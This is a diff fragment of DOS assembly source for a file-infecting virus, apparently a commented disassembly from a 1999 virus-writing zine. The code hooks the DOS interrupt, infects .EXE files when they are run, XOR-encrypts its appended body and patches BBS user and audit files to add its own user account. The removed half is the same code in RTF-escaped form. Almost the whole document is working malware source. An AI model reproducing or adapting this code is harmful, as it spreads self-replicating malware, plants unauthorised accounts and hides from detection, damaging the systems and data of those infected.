+Save_Handle_1:  MOV     BX, AX                  ; Save filehandle in BX.
+
+                MOV     AX, 4200h               ; Seek to some offset.
+                MOV     CX, 0
+                MOV     DX, 2054
+                INT     21h
+
+                MOV     AH, 3Fh                 ; Read-in 2 bytes.
+                MOV     DX, OFFSET User_Record
+                MOV     CX, 2
+                INT     21h
+
+                MOV     BP, WORD PTR User_Record ; Fetch the word that was
+                                                 ; just read. Probably a
+                                                 ; record counter.
+
+                MOV     AH, 3Fh                 ; Read-in next 4 bytes.
+                MOV     DX, OFFSET User_Record
+                MOV     CX, 4
+                INT     21h
+
+                MOV     File_Pos_Low, 2060
+                MOV     File_Pos_High, 0
+
+Record_Loop:    DEC     BP                      ; Decrease count.
+
+                CMP     BP, 0                   ; *** Obsolete instruction.
+                JE      Close_File_1
+
+                MOV     AH, 3Fh                 ; Read block of 38 bytes.
+                MOV     DX, OFFSET User_Record
+                MOV     CX, 38
+                ADD     File_Pos_Low, 38        ; Note next fileposition.
+                ADC     File_Pos_High, 0
+                INT     21h
+
+                CALL    Locate_Records          ; Is it a record the virus is
+                JNC     Record_Loop             ; looking for?
+
+                MOV     AX, 4200h               ; Seek to some offset.
+                MOV     CX, Patch_Pos_High
+                MOV     DX, Patch_Pos_Low
+                ADD     DX, 220
+                ADC     CX, 0
+                INT     21h
+
+                MOV     BYTE PTR User_Record, 1
+
+                MOV     AH, 40h                 ; Write 0x01 into this file.
+                MOV     CX, 1
+                MOV     DX, OFFSET User_Record
+                INT     21h
+
+                MOV     AX, 4200h               ; Restore fileposition.
+                MOV     CX, File_Pos_High
+                MOV     DX, File_Pos_Low
+                INT     21h
+
+                JMP     Record_Loop             ; And continue the loop.
+
+Close_File_1:   MOV     AH, 3Eh                 ; Close the userfile.
+                INT     21h
+
+Hack_Audit:     PUSH    DS                      ; ES = CS.
+		POP	ES
+
+                MOV     AX, 3D02h               ; Open audit-file.
+                MOV     DX, OFFSET Audit_File
+                INT     21h
+                JNC     Save_Handle_2
+
+                JMP     Exit_Hack_BBS
+
+Save_Handle_2:  MOV     BX, AX                  ; Save filehandle in BX.
+
+                MOV     File_Pos_Low, 2054
+                MOV     File_Pos_High, 0
+
+Find_File_Name: MOV     AX, 4200h               ; Seek to some offset.
+                MOV     DX, File_Pos_Low
+                XOR     CX, CX
+                ADD     DX, 76
+                ADC     CX, File_Pos_High
+                INT     21h
+
+                MOV     AH, 3Fh                 ; Read-in some path.
+                MOV     DX, OFFSET User_Record
+                MOV     CX, 20
+                INT     21h
+                JC      Close_File_2
+
+                MOV     Record_Byte, 0
+
+                MOV     DI, OFFSET Puppet_String
+                MOV     SI, OFFSET User_Record
+
+                CMP     BYTE PTR [SI+2], ':'    ; A driveletter is supplied?
+                JNE     Comp_File_Name
+
+                ADD     SI, 4                   ; If so then skip it.
+
+Comp_File_Name: MOV     AX, 121Eh               ; Compare filenames.
+                INT     2Fh                     ; (internal M$-DOS 3.0+).
+                JNZ     Go_Next_Name
+
+                SUB     SI, OFFSET User_Record  ; Calculate start of filename
+                                                ; in string.
+
+                MOV     AX, 4200h               ; Seek to some entry.
+                MOV     DX, File_Pos_Low
+                ADD     DX, 76
+                XOR     CX, CX
+                ADC     CX, File_Pos_High
+                ADD     DX, SI
+                ADC     CX, 0
+                INT     21h
+
+                MOV     DX, OFFSET User_Name    ; Add virus' own user.
+                MOV     AH, 40h
+                MOV     CX, 20
+                SUB     CX, SI
+                INT     21h
+
+                JMP     Read_Offset
+
+Go_Next_Name:   ADD     DI, 34                  ; Next name.
+
+                CMP     BYTE PTR [DI-4], 0      ; Did all names so far?
+                JNE     Comp_File_Name          ; Else go on.
+
+Read_Offset:    MOV     AX, 4201h               ; Seek 40 bytes further
+                MOV     CX, 0                   ; from current fileposition.
+                MOV     DX, 40
+                INT     21h
+
+                MOV     AH, 3Fh                 ; Read-in some offset.
+                MOV     DX, OFFSET File_Pos_High
+                MOV     CX, 4
+                INT     21h
+
+                DB      83h, 3Eh, 7Fh, 1, 0FFh
+
+;*              CMP     File_Pos_High, 0FFFFh   ; Is it a valid offset?
+                JE      Close_File_2
+
+                JMP     Find_File_Name
+
+Close_File_2:   MOV     AH, 3Eh                 ; Close audit-file.
+                INT     21h
+
+Exit_Hack_BBS:  CALL    Restore_Ints
+                CALL    Restore_Regs
+
+                CLI                             ; Restore original stack.
+                MOV     SP, CS:Old_SP
+                MOV     SS, CS:Old_SS
+                STI
+
+                JMP     Exit_i08h_Sub
+
+Clr_i08h_Busy:  MOV     CS:Busy_Flag_i08h, 0    ; OK, the virus is done here.
+
+Exit_i08h_Sub:  POP     DS
+		POP	BX
+
+		RETN
+
+New_Int21h:
+                STI                             ; Enable hardware interrupts.
+
+                CMP     AX, 0ABCDh              ; Residency-check?
+                JNE     Check_For_Exec
+
+                MOV     AX, 1234h               ; Return virus' marker.
+                IRET
+
+Check_For_Exec: CMP     AX, 4B00h               ; Program execute?
+                JNE     JMP_Int21h
+
+                MOV     CS:Busy_Flag_i21h, 1    ; Set INT 21h busy-flag.
+
+                CALL    Infect_File
+
+                MOV     CS:Busy_Flag_i21h, 0    ; Clear INT 21h busy-flag.
+
+JMP_Int21h:     DB      0EAh                    ; JMP to the old INT 21h.
+Int21h          DW      0, 0
+
+Infect_File:
+                MOV     CS:Old_SS, SS           ; Save current stack.
+                MOV     CS:Old_SP, SP
+
+                CLI                             ; Set own stack.
+		PUSH	CS
+		POP	SS
+                MOV     SP, OFFSET End_Body + 256
+                STI
+
+                CALL    Save_Regs
+
+                CLD
+
+                MOV     AX, 4300h               ; Get file's attributes.
+                INT     21h
+                JNC     Save_Attr
+
+                JMP     Exit_Infect
+
+Save_Attr:      MOV     CS:File_Attributes, CX  ; Save original attributes.
+
+                MOV     CS:Path_Offset, DX      ; Save address of path.
+                MOV     CS:Path_Segment, DS
+
+                XOR     CX, CX                  ; Blank file's attributes.
+                MOV     AX, 4301h
+                INT     21h
+                JNC     Open_File
+
+                JMP     Exit_Infect
+
+Open_File:      MOV     AX, 3D02h               ; Open the file.
+                INT     21h
+                JNC     Save_Handle
+
+                JMP     Exit_Infect
+
+Save_Handle:    MOV     BX, AX                  ; Save filehandle in BX.
+
+		PUSH	CS
+		POP	DS
+
+                CALL    Hook_Ints               ; Hook INT 23h & INT 24h.
+
+                MOV     AH, 3Fh                 ; Read file's header.
+                MOV     CX, 24
+                MOV     DX, OFFSET Header
+                INT     21h
+                JNC     Check_For_EXE
+
+                JMP     Close_File_3
+
+Check_For_EXE:  CMP     EXE_ID, 'ZM'            ; Is it an .EXE-file?
+                JE      Check_Infected
+
+                JMP     Close_File_3
+
+Check_Infected: CMP     Checksum, 0DEADh        ; Is it already infected?
+                JNE     Get_File_Size
+
+                JMP     Close_File_3
+
+Get_File_Size:  CALL    Seek_EOF                ; Get file's size.
+
+                PUSH    AX                      ; Save filesize on the stack.
+		PUSH	DX
+
+                CALL    Calc_Image_Size         ; Get imagesize in DX:CX.
+
+                POP     AX                      ; Subtract the imagesize
+                SUB     DX, AX                  ; from the filesize.
+
+                POP     AX
+                SUB     CX, AX
+
+                ADD     CX, DX                  ; No remainder? Then the file
+                JZ      Save_File_Size          ; has no internal overlays.
+
+                JMP     Close_File_3
+
+Save_File_Size: MOV     BP, AX                  ; Lower word of filesize.
+
+                MOV     AX, 5700h               ; Get file's date & time.
+                INT     21h
+
+                PUSH    DX                      ; Save it on the stack.
+		PUSH	CX
+
+                CALL    Append_Virus
+
+                MOV     Checksum, 0DEADh        ; Mark file as infected.
+
+                MOV     Host_IP, 0              ; File is paragraph padded
+                                                ; so IP is always 0.
+                CALL    Calc_Image_Size
+
+                MOV     AX, CX
+
+                MOV     CX, 4
+
+Div_Image_2:    SHR     DX, 1                   ; Divide the filesize into
+                RCR     AX, 1                   ; segments.
+
+                LOOP    Div_Image_2
+
+                SUB     AX, Header_Size_16      ; Minus the headersize to
+
                                                 ; get the virus' new CS:IP.
-\par 
-\par                 INC     AX                      ; Increment CS (for padding).
-\par                 MOV     Host_CS, AX             ; Set the virus' new CS.
-\par 
-\par                 MOV     Host_SS, AX             ; Set the virus' new stack.
-\par                 MOV     Host_SP, (Virus_Size + 256)
-\par 
-\par                 MOV     AX, Virus_Size          ; Size of virus,
-\par                 ADD     AX, BP                  ; plus padding-byte count.
-\par 
-\par                 MOV     CX, AX
-\par 
-\par                 AND     AX, 511                 ; Size MOD 512.
-\par 
-\par                 SHR     CX, 1                   ; Divide size in 512-byte
-\par                 SHR     CX, 1                   ; pages.
-\par                 SHR     CX, 1
-\par                 SHR     CX, 1
-\par                 SHR     CX, 1
-\par                 SHR     CX, 1
-\par                 SHR     CX, 1
-\par                 SHR     CX, 1
-\par                 SHR     CX, 1
-\par 
-\par                 ADD     Image_Mod_512, AX       ; Update remainder.
-\par 
-\par                 CMP     Image_Mod_512, 512      ; Overflow?
-\par                 JB      Update_512_P
-\par 
-\par                 SUB     Image_Mod_512, 512      ; Then adjust remainder.
-\par 
-\par                 INC     File_512_Pages          ; And 512-count.
-\par 
-\par Update_512_P:   ADD     File_512_Pages, CX      ; Update 512-count.
-\par 
-\par                 MOV     AX, 4200h               ; Seek the file's beginning.
-\par                 XOR     CX, CX
-\par                 XOR     DX, DX
-\par                 INT     21h
-\par 
-\par                 MOV     AH, 40h                 ; Write updated header.
-\par                 MOV     CX, 24
-\par                 MOV     DX, OFFSET Header
-\par                 INT     21h
-\par 
-\par                 POP     CX                      ; Restore file's original
-\par                 POP     DX                      ; date & time.
-\par                 MOV     AX, 5701h
-\par                 INT     21h
-\par 
-\par Close_File_3:   MOV     AH, 3Eh                 ; Close the file.
-\par                 INT     21h
-\par 
-\par                 MOV     CX, CS:File_Attributes  ; Restore file's original
-\par                 MOV     DX, CS:Path_Offset      ; attributes.
-\par                 MOV     AX, CS:Path_Segment
-\par                 MOV     DS, AX
-\par                 MOV     AX, 4301h
-\par                 INT     21h
-\par 
-\par                 CALL    Restore_Ints            ; Release INT 23h & INT 24h.
-\par 
-\par Exit_Infect:    CALL    Restore_Regs            ; Restore original registers.
-\par 
-\par                 CLI                             ; Restore the original stack.
-\par                 MOV     SP, CS:Old_SP
-\par                 MOV     SS, CS:Old_SS
-\par                 STI
-\par 
-\par \tab \tab RETN
-\par 
-\par 
-\par Seek_EOF:
-\par                 MOV     AX, 4202h               ; Seek to the file's end.
-\par                 XOR     CX, CX
-\par                 XOR     DX, DX
-\par                 INT     21h
-\par 
-\par \tab \tab RETN
-\par 
-\par 
-\par Append_Virus:
-\par                 MOV     CX, BP                  ; Lower word of filesize.
-\par 
-\par                 XOR     CL, 0FFh                ; Calculate number of bytes
-\par                 AND     CX, 15                  ; add for padding.
-\par \tab \tab INC\tab CX
-\par 
-\par                 MOV     BP, CX                  ; Save number of padding
-\par                                                 ; bytes in BP.
-\par 
-\par                 MOV     AH, 40h                 ; Pad the file to a paragraph
-\par                 INT     21h                     ; boundary.
-\par 
-\par                 XOR     AX, AX                  ; Zero ES.
-\par                 MOV     ES, AX
-\par 
-\par                 MOV     AL, ES:[46Ch]           ; Use BIOS tick-count as
-\par                 MOV     Decryption_Key, AL      ; random encryption-key.
-\par 
-\par                 XOR     DX, DX                  ; Write decryptor to file.
-\par                 MOV     CX, OFFSET Encrypted
-\par                 MOV     AH, 40h
-\par                 INT     21h
-\par 
-\par                 MOV     SI, OFFSET Encrypted    ; Start to encrypt.
-\par 
-\par                 MOV     CX, 2                   ; 2 bytes to write.
-\par 
-\par                 SUB     SP, 2                   ; Reserve a word on the stack.
-\par                 MOV     DX, SP
-\par 
-\par Encrypt_Word:   XCHG    BX, DX                  ; BX = SP.
-\par                 LODSW                           ; Fetch next word.
-\par 
-\par                 XOR     AL, Decryption_Key      ; Encrypt 1st fetched byte.
-\par                 XOR     AH, Decryption_Key      ; Encrypt 2nd fetched byte.
-\par 
-\par                 MOV     [BX], AX                ; Store the encrypted word.
-\par 
-\par                 XCHG    BX, DX                  ; Append the encrypted word
-\par                 MOV     AH, 40h                 ; to the file.
-\par                 INT     21h
-\par 
-\par                 CMP     SI, OFFSET End_Body     ; Encrypted the entire body?
-\par                 JB      Encrypt_Word            ; Else just go on.
-\par 
-\par                 ADD     SP, 2                   ; Restore stack.
-\par 
-\par \tab \tab RETN
-\par 
-\par 
-\par Calc_Image_Size:
-\par 
-\par                 MOV     AX, File_512_Pages
-\par 
-\par                 DB      83h, 0F8h, 0
-\par 
-\par ;*              CMP     AX, 0                   ; *** Is always more than 0.
-\par                 JZ      Mul_512_Pages
-\par 
-\par                 DEC     AX                      ; Undo up-round.
-\par 
-\par Mul_512_Pages:  MOV     CX, 512                 ; Calculate imagesize in
-\par                 MUL     CX                      ; 512-byte pages.
-\par 
-\par                 MOV     CX, AX
-\par 
-\par                 ADD     CX, Image_Mod_512       ; Add the remaining count.
-\par                 ADC     DX, 0
-\par 
-\par \tab \tab RETN
-\par 
-\par 
-\par Return_Address  DW      0
-\par 
-\par 
-\par Save_Regs:
-\par \tab \tab PUSH\tab BP
-\par                 MOV     BP, SP
-\par 
-\par                 MOV     BP, [BP+2]              ; Get sub's return-address.
-\par                 MOV     CS:Return_Address, BP   ; Save it.
-\par 
-\par \tab \tab POP\tab BP
-\par 
-\par                 ADD     SP, 2                   ; Remove return-address from
-\par                                                 ; the stack.
-\par 
-\par                 PUSH    AX                      ; Save all registers.
-\par \tab \tab PUSH\tab BX
-\par \tab \tab PUSH\tab CX
-\par \tab \tab PUSH\tab DX
-\par \tab \tab PUSH\tab SI
-\par \tab \tab PUSH\tab DI
-\par \tab \tab PUSH\tab BP
-\par \tab \tab PUSH\tab ES
-\par \tab \tab PUSH\tab DS
-\par                 PUSHF                           ; *** Pointless, since the
-\par                                                 ; flags are already changed.
-\par 
-\par                 JMP     CS:Return_Address       ; And JMP to return-address.
-\par 
-\par 
-\par Restore_Regs:
-\par                 POP     AX                      ; POP return-address,
-\par                 MOV     CS:Return_Address, AX   ; and store it.
-\par 
-\par                 POPF                            ; Restore all registers.
-\par \tab \tab POP\tab DS
-\par \tab \tab POP\tab ES
-\par \tab \tab POP\tab BP
-\par \tab \tab POP\tab DI
-\par \tab \tab POP\tab SI
-\par \tab \tab POP\tab DX
-\par \tab \tab POP\tab CX
-\par \tab \tab POP\tab BX
-\par \tab \tab POP\tab AX
-\par 
-\par                 JMP     CS:Return_Address       ; JMP to return-address.
-\par 
-\par 
-\par Int_23h         DW      0, 0
-\par Int_24h         DW      0, 0
-\par 
-\par 
-\par New_Int24h:
-\par                 MOV     AX, 0
-\par New_Int23h:     IRET
-\par 
-\par 
-\par Locate_Records:
-\par 
-\par                 MOV     DI, OFFSET Seek_Entries
-\par 
-\par Find_Record:    MOV     SI, OFFSET User_Record
-\par                 MOV     CX, 34                  ; 34 bytes to compare.
-\par 
-\par Compare_Name:   MOV     AL, [SI]                ; Fetch byte of what the
-\par                                                 ; virus is looking for.
-\par 
-\par                 CMP     AL, [DI]                ; Is it a match?
-\par                 JNE     Go_Next_Record
-\par 
-\par                 INC     SI                      ; Next byte.
-\par \tab \tab INC\tab DI
-\par 
-\par                 LOOP    Compare_Name            ; Do it for all 34 bytes.
-\par 
-\par                 STC
-\par 
-\par                 JMP     Exit_Rec_Find
-\par 
-\par Go_Next_Record: ADD     DI, CX                  ; Go to next record.
-\par 
-\par                 CMP     BYTE PTR [DI], 0        ; This is the last record?
-\par                 JNE     Find_Record
-\par 
-\par                 CLC
-\par 
-\par Exit_Rec_Find:  RETN
-\par 
-\par 
-\par Hook_Ints:
-\par \tab \tab PUSH\tab BX
-\par \tab \tab PUSH\tab DX
-\par 
-\par                 MOV     AX, 3523h               ; Get INT 23h's address.
-\par                 INT     21h
-\par 
-\par                 MOV     Int_23h, BX             ; Store it.
-\par                 MOV     Int_23h+2, ES
-\par 
-\par                 INC     AX                      ; Get INT 24h's address.
-\par                 INT     21h
-\par 
-\par                 MOV     Int_24h, BX             ; Store it.
-\par                 MOV     Int_24h+2, ES
-\par 
-\par                 MOV     AH, 25h                 ; Hook INT 24h.
-\par                 MOV     DX, OFFSET New_Int24h
-\par                 INT     21h
-\par 
-\par                 DEC     AX                      ; Hook INT 23h.
-\par                 MOV     DX, OFFSET New_Int23h
-\par                 INT     21h
-\par 
-\par \tab \tab POP\tab DX
-\par \tab \tab POP\tab BX
-\par 
-\par \tab \tab RETN
-\par 
-\par 
-\par Restore_Ints:
-\par                 LDS     DX,DWORD PTR CS:Int_23h ; Restore original INT 23h.
-\par                 MOV     AX, 2523h
-\par                 INT     21h
-\par 
-\par                 LDS     DX, DWORD PTR CS:Int_24h    ; Ditto with INT 24h.
-\par \tab \tab INC\tab AX
-\par                 INT     21h
-\par 
-\par                 RETN
-\par End_Body:
-\par 
-\par 
-\par Carrier:
-\par                 MOV     AX, 4C00h
-\par                 INT     21h
-\par 
-\par \tab \tab END\tab START
-\par 
-\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par 
-\par }
+
+                INC     AX                      ; Increment CS (for padding).
+                MOV     Host_CS, AX             ; Set the virus' new CS.
+
+                MOV     Host_SS, AX             ; Set the virus' new stack.
+                MOV     Host_SP, (Virus_Size + 256)
+
+                MOV     AX, Virus_Size          ; Size of virus,
+                ADD     AX, BP                  ; plus padding-byte count.
+
+                MOV     CX, AX
+
+                AND     AX, 511                 ; Size MOD 512.
+
+                SHR     CX, 1                   ; Divide size in 512-byte
+                SHR     CX, 1                   ; pages.
+                SHR     CX, 1
+                SHR     CX, 1
+                SHR     CX, 1
+                SHR     CX, 1
+                SHR     CX, 1
+                SHR     CX, 1
+                SHR     CX, 1
+
+                ADD     Image_Mod_512, AX       ; Update remainder.
+
+                CMP     Image_Mod_512, 512      ; Overflow?
+                JB      Update_512_P
+
+                SUB     Image_Mod_512, 512      ; Then adjust remainder.
+
+                INC     File_512_Pages          ; And 512-count.
+
+Update_512_P:   ADD     File_512_Pages, CX      ; Update 512-count.
+
+                MOV     AX, 4200h               ; Seek the file's beginning.
+                XOR     CX, CX
+                XOR     DX, DX
+                INT     21h
+
+                MOV     AH, 40h                 ; Write updated header.
+                MOV     CX, 24
+                MOV     DX, OFFSET Header
+                INT     21h
+
+                POP     CX                      ; Restore file's original
+                POP     DX                      ; date & time.
+                MOV     AX, 5701h
+                INT     21h
+
+Close_File_3:   MOV     AH, 3Eh                 ; Close the file.
+                INT     21h
+
+                MOV     CX, CS:File_Attributes  ; Restore file's original
+                MOV     DX, CS:Path_Offset      ; attributes.
+                MOV     AX, CS:Path_Segment
+                MOV     DS, AX
+                MOV     AX, 4301h
+                INT     21h
+
+                CALL    Restore_Ints            ; Release INT 23h & INT 24h.
+
+Exit_Infect:    CALL    Restore_Regs            ; Restore original registers.
+
+                CLI                             ; Restore the original stack.
+                MOV     SP, CS:Old_SP
+                MOV     SS, CS:Old_SS
+                STI
+
+		RETN
+
+Seek_EOF:
+                MOV     AX, 4202h               ; Seek to the file's end.
+                XOR     CX, CX
+                XOR     DX, DX
+                INT     21h
+
+		RETN
+
+Append_Virus:
+                MOV     CX, BP                  ; Lower word of filesize.
+
+                XOR     CL, 0FFh                ; Calculate number of bytes
+                AND     CX, 15                  ; add for padding.
+		INC	CX
+
+                MOV     BP, CX                  ; Save number of padding
+                                                ; bytes in BP.
+
+                MOV     AH, 40h                 ; Pad the file to a paragraph
+                INT     21h                     ; boundary.
+
+                XOR     AX, AX                  ; Zero ES.
+                MOV     ES, AX
+
+                MOV     AL, ES:[46Ch]           ; Use BIOS tick-count as
+                MOV     Decryption_Key, AL      ; random encryption-key.
+
+                XOR     DX, DX                  ; Write decryptor to file.
+                MOV     CX, OFFSET Encrypted
+                MOV     AH, 40h
+                INT     21h
+
+                MOV     SI, OFFSET Encrypted    ; Start to encrypt.
+
+                MOV     CX, 2                   ; 2 bytes to write.
+
+                SUB     SP, 2                   ; Reserve a word on the stack.
+                MOV     DX, SP
+
+Encrypt_Word:   XCHG    BX, DX                  ; BX = SP.
+                LODSW                           ; Fetch next word.
+
+                XOR     AL, Decryption_Key      ; Encrypt 1st fetched byte.
+                XOR     AH, Decryption_Key      ; Encrypt 2nd fetched byte.
+
+                MOV     [BX], AX                ; Store the encrypted word.
+
+                XCHG    BX, DX                  ; Append the encrypted word
+                MOV     AH, 40h                 ; to the file.
+                INT     21h
+
+                CMP     SI, OFFSET End_Body     ; Encrypted the entire body?
+                JB      Encrypt_Word            ; Else just go on.
+
+                ADD     SP, 2                   ; Restore stack.
+
+		RETN
+
+Calc_Image_Size:
+
+                MOV     AX, File_512_Pages
+
+                DB      83h, 0F8h, 0
+
+;*              CMP     AX, 0                   ; *** Is always more than 0.
+                JZ      Mul_512_Pages
+
+                DEC     AX                      ; Undo up-round.
+
+Mul_512_Pages:  MOV     CX, 512                 ; Calculate imagesize in
+                MUL     CX                      ; 512-byte pages.
+
+                MOV     CX, AX
+
+                ADD     CX, Image_Mod_512       ; Add the remaining count.
+                ADC     DX, 0
+
+		RETN
+
+Return_Address  DW      0
+
+Save_Regs:
+		PUSH	BP
+                MOV     BP, SP
+
+                MOV     BP, [BP+2]              ; Get sub's return-address.
+                MOV     CS:Return_Address, BP   ; Save it.
+
+		POP	BP
+
+                ADD     SP, 2                   ; Remove return-address from
+                                                ; the stack.
+
+                PUSH    AX                      ; Save all registers.
+		PUSH	BX
+		PUSH	CX
+		PUSH	DX
+		PUSH	SI
+		PUSH	DI
+		PUSH	BP
+		PUSH	ES
+		PUSH	DS
+                PUSHF                           ; *** Pointless, since the
+                                                ; flags are already changed.
+
+                JMP     CS:Return_Address       ; And JMP to return-address.
+
+Restore_Regs:
+                POP     AX                      ; POP return-address,
+                MOV     CS:Return_Address, AX   ; and store it.
+
+                POPF                            ; Restore all registers.
+		POP	DS
+		POP	ES
+		POP	BP
+		POP	DI
+		POP	SI
+		POP	DX
+		POP	CX
+		POP	BX
+		POP	AX
+
+                JMP     CS:Return_Address       ; JMP to return-address.
+
+Int_23h         DW      0, 0
+Int_24h         DW      0, 0
+
+New_Int24h:
+                MOV     AX, 0
+New_Int23h:     IRET
+
+Locate_Records:
+
+                MOV     DI, OFFSET Seek_Entries
+
+Find_Record:    MOV     SI, OFFSET User_Record
+                MOV     CX, 34                  ; 34 bytes to compare.
+
+Compare_Name:   MOV     AL, [SI]                ; Fetch byte of what the
+                                                ; virus is looking for.
+
+                CMP     AL, [DI]                ; Is it a match?
+                JNE     Go_Next_Record
+
+                INC     SI                      ; Next byte.
+		INC	DI
+
+                LOOP    Compare_Name            ; Do it for all 34 bytes.
+
+                STC
+
+                JMP     Exit_Rec_Find
+
+Go_Next_Record: ADD     DI, CX                  ; Go to next record.
+
+                CMP     BYTE PTR [DI], 0        ; This is the last record?
+                JNE     Find_Record
+
+                CLC
+
+Exit_Rec_Find:  RETN
+
+Hook_Ints:
+		PUSH	BX
+		PUSH	DX
+
+                MOV     AX, 3523h               ; Get INT 23h's address.
+                INT     21h
+
+                MOV     Int_23h, BX             ; Store it.
+                MOV     Int_23h+2, ES
+
+                INC     AX                      ; Get INT 24h's address.
+                INT     21h
+
+                MOV     Int_24h, BX             ; Store it.
+                MOV     Int_24h+2, ES
+
+                MOV     AH, 25h                 ; Hook INT 24h.
+                MOV     DX, OFFSET New_Int24h
+                INT     21h
+
+                DEC     AX                      ; Hook INT 23h.
+                MOV     DX, OFFSET New_Int23h
+                INT     21h
+
+		POP	DX
+		POP	BX
+
+		RETN
+
+Restore_Ints:
+                LDS     DX,DWORD PTR CS:Int_23h ; Restore original INT 23h.
+                MOV     AX, 2523h
+                INT     21h
+
+                LDS     DX, DWORD PTR CS:Int_24h    ; Ditto with INT 24h.
+		INC	AX
+                INT     21h
+
+                RETN
+End_Body:
+
+Carrier:
+                MOV     AX, 4C00h
+                INT     21h
+
+		END	START
+
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
  
